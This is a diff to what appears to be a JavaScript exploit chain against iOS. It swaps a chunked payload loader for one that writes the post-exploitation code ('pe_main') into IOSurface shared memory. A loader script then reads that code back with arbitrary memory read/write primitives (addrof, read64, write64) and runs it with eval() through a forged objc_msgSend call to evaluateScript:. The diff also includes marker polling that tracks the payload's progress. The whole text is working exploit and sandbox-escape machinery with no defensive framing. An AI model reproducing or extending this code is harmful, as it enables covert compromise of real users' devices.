@@ -7240,6 +7240,7 @@
     LOG("[DIAG] spawn_pe: step 0 - prepare PE data");
     let pe_stage1_js_data = 0n;
     let pe_main_chunks = [];
+    let pe_main_combined = '';
     let pe_post_js_data = 0n;
     if (integrated) {
       let pe_stage1_js_data_array = new Uint8Array([
@@ -7678,14 +7679,13 @@
         0x20, 0x7d, 0x0a, 0x20, 0x20, 0x7d, 0x3b, 0x0a, 0x7d, 0x29, 0x28, 0x29, 0x3b
       ]);;;
       pe_stage1_js_data = gpuCopyBuffer(read64(addrof(pe_stage1_js_data_array) + 0x10n), BigInt(pe_stage1_js_data_array.length));
+      // Concatenate all pe_main JS files for IOSurface loader approach
       var pe_main_chunk_files = ['pe_main.js', 'pe_main_modules_1.js', 'pe_main_modules_2.js', 'pe_main_modules_3.js', 'pe_main_entry.js'];
-      pe_main_chunks = pe_main_chunk_files.map(function(f) {
-        let s = getJS(f);
-        let utf8 = new TextEncoder().encode(s);
-        let bytes = new Uint8Array(utf8.length + 1);
-        bytes.set(utf8);
-        return gpuCopyBuffer(read64(addrof(bytes) + 0x10n), BigInt(bytes.length));
-      });
+      pe_main_combined = '';
+      for (let fi = 0; fi < pe_main_chunk_files.length; fi++) {
+        pe_main_combined += getJS(pe_main_chunk_files[fi]);
+      }
+      pe_main_chunks = []; // No longer needed - using IOSurface loader instead
     } else {
       pe_stage1_js_data = g_pe_stage1_js_data;
       pe_main_chunks = [g_pe_main_js_data];
@@ -7955,29 +7955,76 @@
     }
     LOG("[DIAG] spawn_pe: step 11 - increase stack limit for pe_main");
     mpd_increase_stack_limit();
-    LOG(`[MPD] SPLIT-CHUNK: evaluating ${pe_main_chunks.length} chunks sequentially for pe_main...`);
-    for (let ci = 0; ci < pe_main_chunks.length; ci++) {
-      LOG(`[MPD] SPLIT-CHUNK: chunk ${ci}/${pe_main_chunks.length}...`);
-      let chunk_data = pe_main_chunks[ci];
-      // Preview chunk head
-      let chunk_head = uread64(chunk_data);
-      let preview = "";
-      for (let i = 0; i < 8; i++) {
-        let b = Number((chunk_head >> BigInt(i * 8)) & 0xFFn);
-        if (b === 0) break;
-        preview += String.fromCharCode(b);
+    // === IOSurface Loader Approach ===
+    // Write pe_main JS code to IOSurface for in-context loader to read via eval()
+    LOG("[MPD] IOSURFACE-LOADER: preparing pe_main data for IOSurface...");
+    // Step 1: Create loader CFString FIRST (before writing data to avoid mpd_memwrite bounce buffer overlap at 0x20000)
+    let loader_script = `(function() {
+  var _fobuf, _surf;
+  try { _fobuf = uread64(addrof(func_offsets_array) + 0x10n); } catch(e) { return; }
+  try { _surf = uread64(_fobuf + 14n * 0x8n); } catch(e) { return; }
+  try { write64(_surf + 0x3F00n, 0x4c4f414445523100n); } catch(e) {} // LOADER1
+  try {
+    var total_bytes = Number(uread64(_surf + 0x3E00n));
+    var DATA_START = 0x4000n;
+    var chunks = [];
+    for (var offset = 0; offset < total_bytes; offset += 8) {
+      var val = uread64(_surf + DATA_START + BigInt(offset));
+      for (var j = 0; j < 8; j++) {
+        var b = Number((val >> BigInt(j * 8)) & 0xFFn);
+        if (b === 0 || offset + j >= total_bytes) break;
+        chunks.push(String.fromCharCode(b));
       }
-      LOG(`[MPD] SPLIT-CHUNK: chunk ${ci} head="${preview}"`);
-      let chunk_cfstring = mpd_create_cfstring(chunk_data);
-      let chunk_selector = mpd_sel_registerName(mpd_get_cstring("evaluateScript:"));
-      let chunkStart = Date.now();
-      let chunk_result = mpd_fcall_internal(OBJC_MSGSEND, ctx, chunk_selector, chunk_cfstring, 0n, 0n, 0n, 0n, 0n, false, false, 120000n, surface_address);
-      let elapsed = Date.now() - chunkStart;
-      LOG(`[MPD] SPLIT-CHUNK: chunk ${ci} returned ${chunk_result.hex()} in ${elapsed}ms`);
-      if (chunk_result == 0xDEADn) {
-        LOG(`[MPD] SPLIT-CHUNK: chunk ${ci} TIMED OUT! Aborting further chunks.`);
-        break;
+    }
+    var code = chunks.join("");
+    try { write64(_surf + 0x3F00n, 0x4c4f414445523200n); } catch(e) {} // LOADER2
+    eval(code);
+    try { write64(_surf + 0x3F00n, 0x4c4f414445523300n); } catch(e) {} // LOADER3
+  } catch(e) {
+    try { write64(_surf + 0x3F00n, 0x4552524f52454545n); } catch(e2) {} // EERROR
+  }
+})();`;
+    let loader_cfstring = mpd_create_cfstring(loader_script);
+    LOG("[MPD] IOSURFACE-LOADER: loader CFString created, size=" + loader_script.length);
+    // Step 2: Write pe_main UTF-8 data to IOSurface at surface_address + 0x4000
+    if (pe_main_combined.length > 0) {
+      let pe_main_utf8 = new TextEncoder().encode(pe_main_combined);
+      let total_bytes = BigInt(pe_main_utf8.length);
+      LOG("[MPD] IOSURFACE-LOADER: pe_main combined size=" + pe_main_utf8.length + " bytes");
+      uwrite64(surface_address + 0x3E00n, total_bytes);
+      // Copy UTF-8 bytes to a local buffer, then memcpy to IOSurface
+      let pe_main_buf_bytes = new Uint8Array(pe_main_utf8.length + 1);
+      pe_main_buf_bytes.set(pe_main_utf8);
+      let pe_main_local_buf = gpuCopyBuffer(read64(addrof(pe_main_buf_bytes) + 0x10n), BigInt(pe_main_buf_bytes.length));
+      memcpy(surface_address + 0x4000n, pe_main_local_buf, total_bytes);
+      LOG("[MPD] IOSURFACE-LOADER: pe_main data written to IOSurface[0x4000+], " + total_bytes + " bytes");
+    } else if (pe_main_chunks.length > 0) {
+      // Fallback: integrated=false path - write single chunk data to IOSurface
+      LOG("[MPD] IOSURFACE-LOADER: fallback path for non-integrated mode");
+      // For non-integrated mode, read chunk data and write to IOSurface
+      let chunk_data = pe_main_chunks[0];
+      let chunk_size = 0n;
+      // Determine size: read until null byte (crude but works for CFString data)
+      for (let off = 0n; off < 0x50000n; off += 8n) {
+        let val = uread64(chunk_data + off);
+        if (val === 0n) { chunk_size = off; break; }
       }
+      if (chunk_size === 0n) chunk_size = 0x50000n;
+      uwrite64(surface_address + 0x3E00n, chunk_size);
+      memcpy(surface_address + 0x4000n, chunk_data, chunk_size);
+      LOG("[MPD] IOSURFACE-LOADER: fallback chunk data written, " + chunk_size + " bytes");
+    } else {
+      LOG("[MPD] IOSURFACE-LOADER: ERROR - no pe_main data available!");
+      return;
+    }
+    // Step 3: Evaluate the loader script via mpd_fcall_internal with 120s timeout
+    let loader_selector = mpd_sel_registerName(mpd_get_cstring("evaluateScript:"));
+    let loaderStart = Date.now();
+    let loader_result = mpd_fcall_internal(OBJC_MSGSEND, ctx, loader_selector, loader_cfstring, 0n, 0n, 0n, 0n, 0n, false, false, 120000n, surface_address);
+    let loaderElapsed = Date.now() - loaderStart;
+    LOG("[MPD] IOSURFACE-LOADER: loader returned " + loader_result.hex() + " in " + loaderElapsed + "ms");
+    if (loader_result == 0xDEADn) {
+      LOG("[MPD] IOSURFACE-LOADER: TIMED OUT!");
     }
     // [A] Write sbx1-side marker after all chunks evaluated
     uwrite64(surface_address + 0x3F10n, 0x4643414c4c454e44n); // "FCALLEND"
@@ -7991,18 +8038,21 @@
     let fob_markers0 = mpd_read64(new_func_offsets_buffer + 0x3F00n);
     let fob_markers1 = mpd_read64(new_func_offsets_buffer + 0x3F08n);
     LOG(`[MPD] pe_main func_offsets markers: [0x3F00]=${fob_markers0.hex()} [0x3F08]=${fob_markers1.hex()}`);
-    // Poll markers every 10s if at BBBB+MMMM/SSSS (bundle still running)
-    if (pe_marker0 === 0x4242424242424242n && (pe_marker1 === 0x4D4D4D4D4D4D4D4Dn || pe_marker1 === 0x5353535353535353n)) {
-      LOG("[MPD] At BBBB+MMMM/SSSS, polling markers every 10s...");
+    // Poll markers every 10s if pe_main is still running (any non-terminal state)
+    let is_running = pe_marker0 === 0x4c4f414445523100n || pe_marker0 === 0x4c4f414445523200n ||
+      pe_marker0 === 0x5050505050505050n || pe_marker0 === 0x4141414141414141n ||
+      (pe_marker0 === 0x4242424242424242n && (pe_marker1 === 0x4D4D4D4D4D4D4D4Dn || pe_marker1 === 0x5353535353535353n));
+    if (is_running) {
+      LOG("[MPD] pe_main still running, polling markers every 10s...");
       for (let poll = 1; poll <= 36; poll++) {
         let pollStart = Date.now();
         while (Date.now() - pollStart < 10000) { /* sleep 10s */ }
         let pm0 = uread64(surface_address + 0x3F00n);
         let pm1 = uread64(surface_address + 0x3F08n);
-        let elapsed = Date.now() - evaluateStart;
+        let elapsed = Date.now() - loaderStart;
         LOG(`[MPD] poll ${poll*10}s: [0x3F00]=${pm0.hex()} [0x3F08]=${pm1.hex()} elapsed=${elapsed}ms`);
-        if (pm0 === 0x4343434343434343n || pm0 === 0x4444444444444444n) {
-          LOG("[MPD] Bundle complete detected at offset 0x3F00, stopping poll");
+        if (pm0 === 0x4343434343434343n || pm0 === 0x4444444444444444n || pm0 === 0x4c4f414445523300n) {
+          LOG("[MPD] Bundle/eval complete detected at offset 0x3F00, stopping poll");
           pe_marker0 = pm0;
           pe_marker1 = pm1;
           break;
@@ -8019,6 +8069,9 @@
         case 0x4552524f52454545n: LOG("[MPD] pe_main: ERROR thrown in main try block [EERROR]"); break;
         case 0x444941475f4f4b6en: LOG("[MPD] pe_main: DIAG_OK (pe_diag leftover)"); break;
         case 0x4545454545454545n: LOG("[MPD] pe_main: EEEE (pe_diag exception leftover)"); break;
+        case 0x4c4f414445523100n: LOG("[MPD] pe_main: IOSurface loader started [LOADER1]"); break;
+        case 0x4c4f414445523200n: LOG("[MPD] pe_main: IOSurface loader code built, eval() started [LOADER2]"); break;
+        case 0x4c4f414445523300n: LOG("[MPD] pe_main: IOSurface loader eval() completed [LOADER3]"); break;
         default: LOG(`[MPD] pe_main: unknown marker 0x${m.toString(16)}`);
       }
     }
